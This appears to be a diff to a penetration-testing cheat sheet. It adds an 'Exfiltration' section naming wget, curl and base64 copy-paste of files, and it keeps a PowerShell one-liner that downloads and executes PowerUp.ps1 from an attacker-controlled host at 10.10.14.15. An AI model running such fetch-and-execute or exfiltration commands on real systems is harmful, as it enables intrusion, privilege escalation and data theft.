@@ -1,3 +1,8 @@
+__Exfiltration__
+> wget
+> curl
+> base64 encode file, copy contents, then paste where needed
+
 __Windows MISC__
 ```sh
 Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
